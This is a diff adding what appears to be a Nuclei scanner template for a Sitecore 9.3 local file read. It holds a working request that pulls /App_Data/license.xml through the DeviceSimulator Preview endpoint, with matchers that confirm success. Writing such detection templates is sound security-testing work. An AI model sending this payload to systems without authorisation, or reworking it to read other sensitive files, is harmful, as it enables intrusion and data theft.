@@ -1,0 +1,24 @@
+id: sitecore-lfi
+info:
+  name: Sitecore 9.3 - Webroot File Read
+  severity: high
+  tags:
+  - sitecore
+  - lfi
+  - misconfig
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/api/sitecore/Sitecore.Mvc.DeviceSimulator.Controllers.SimulatorController,Sitecore.Mvc.DeviceSimulator.dll/Preview?previewPath=/App_Data/license.xml'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <signedlicense id=
+    - <Signature
+  - type: status
+    status:
+    - 200
